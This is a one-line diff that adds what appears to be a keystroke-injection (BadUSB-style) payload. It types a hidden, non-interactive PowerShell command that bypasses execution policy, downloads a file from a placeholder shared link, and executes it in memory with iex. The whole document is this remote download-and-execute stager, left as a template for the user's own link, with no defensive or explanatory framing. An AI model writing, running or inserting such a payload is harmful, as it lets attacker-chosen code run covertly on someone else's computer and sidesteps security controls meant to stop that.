@@ -1,0 +1,1 @@
+STRING powershell -w h -NoP -NonI -ep Bypass $pl = iwr < Your Shared link for the intended file> dl=1; iex $pl
